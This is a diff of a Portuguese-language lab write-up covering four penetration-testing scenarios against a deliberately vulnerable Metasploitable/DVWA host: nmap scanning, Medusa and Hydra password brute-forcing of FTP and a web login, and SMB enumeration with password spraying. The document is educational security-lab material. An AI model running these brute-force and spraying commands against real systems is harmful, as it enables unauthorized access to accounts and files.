@@ -66,7 +66,7 @@ Cenário 1: Varredura por portas
 
 - Comando Utilizado:
 ```
-	nmap -sV -o docs/varredura_porta.txt -p 21,22,80,445,139 192.168.56.102
+nmap -sV -o docs/varredura_porta.txt -p 21,22,80,445,139 192.168.56.102
 ```
 	
 - Análise de Risco: Diversas portas expostas e abertas permitindo possiveis acessos indevidos.
@@ -79,14 +79,14 @@ Cenário 2: Ataque de Força Bruta em Serviço FTP (vsftpd)
 
 - Comando Utilizado:
 ```	
-	Wordlist Usuários:
-		echo -e "user\nmsfadmin\nadmin\nroot" | tee wordlists/usuarios_comuns.txt
+Wordlist Usuários:
+echo -e "user\nmsfadmin\nadmin\nroot" | tee wordlists/usuarios_comuns.txt
 	
-	Wordlist Senhas:
-		echo -e "password\nola123\n123456\nmsfadmin" | tee wordlists/senhas_fracas.txt
+Wordlist Senhas:
+echo -e "password\nola123\n123456\nmsfadmin" | tee wordlists/senhas_fracas.txt
 	
-	Ataque:
-		medusa -h 192.168.56.102 -U wordlists/usuarios_comuns.txt -P wordlists/senhas_fracas.txt -M ftp -t 4 | tee docs/resultados/force_brute_ftp_output.txt
+Ataque:
+medusa -h 192.168.56.102 -U wordlists/usuarios_comuns.txt -P wordlists/senhas_fracas.txt -M ftp -t 4 | tee docs/resultados/force_brute_ftp_output.txt
 ```
 
 - Análise de Risco: Serviços legados ou mal configurados que permitem autenticação via texto plano e carecem de limitação de tentativas tornam-se alvos fáceis para acesso não autorizado a arquivos confidenciais.
@@ -110,7 +110,7 @@ Cenário 3: Autenticação em Formulário Web (DVWA - Damn Vulnerable Web Applic
 
 - Comando Utilizado:
 ```
-	hydra -L wordlists/usuarios_comuns.txt -P wordlists/senhas_fracas.txt 192.168.56.102 http-form-post "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed" | tee docs/resultados/force_brute_http_Hydra_output.txt
+hydra -L wordlists/usuarios_comuns.txt -P wordlists/senhas_fracas.txt 192.168.56.102 http-form-post "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed" | tee docs/resultados/force_brute_http_Hydra_output.txt
 ```
 
 - Análise de Risco: Páginas de autenticação web sem proteção contra bots, ausência de CAPTCHA e sem limitação de taxa (Rate Limiting) expõem sistemas a ataques automatizados de adivinhação de senhas.
@@ -129,26 +129,26 @@ Cenário 4: Ataque em Cadeia — Enumeração SMB e Password Spraying
 
 	- Enumeração via enum4linux:
 ```
-		all:
-			enum4linux -a 192.168.56.102 | tee docs/resultados/enum4_alvo_output.txt
+	all:
+	enum4linux -a 192.168.56.102 | tee docs/resultados/enum4_alvo_output.txt
 		
-		userlist:
-			enum4linux -U 192.168.56.102 | grep -i "user:" | cut -d '[' -f 2 | cut -d ']' -f 1 | tee wordlists/usuarios_alvo.txt
+	userlist:
+	enum4linux -U 192.168.56.102 | grep -i "user:" | cut -d '[' -f 2 | cut -d ']' -f 1 | tee wordlists/usuarios_alvo.txt
 ```
 	
 	- Password Spraying via Medusa:
 ```
-		medusa -h 192.168.56.102 -U wordlists/usuarios_alvo.txt -P wordlists/senhas_fracas.txt -M smbnt -t 2 | tee docs/resultados/spray_output.txt
+	medusa -h 192.168.56.102 -U wordlists/usuarios_alvo.txt -P wordlists/senhas_fracas.txt -M smbnt -t 2 | tee docs/resultados/spray_output.txt
 ```
 	
 	- Testando acesso anonimo(nulidade) via smbclient:
 ```
-		smbclient -L "//192.168.56.102" -N | tee docs/resultados/smb_null.txt
+	smbclient -L "//192.168.56.102" -N | tee docs/resultados/smb_null.txt
 ```
 
 	- Testando acesso autenticado via smbclient:
 ```
-		echo "msfadmin" | smbclient -L "//192.168.56.102" -U "msfadmin" | tee docs/resultados/smb_msfadmin.txt
+	echo "msfadmin" | smbclient -L "//192.168.56.102" -U "msfadmin" | tee docs/resultados/smb_msfadmin.txt
 ```
 
 - Análise de Risco: O password spraying é uma técnica evasiva perigosa porque evita disparar alertas de bloqueio por tentativas excessivas em uma única conta, distribuindo o risco por toda a organização.
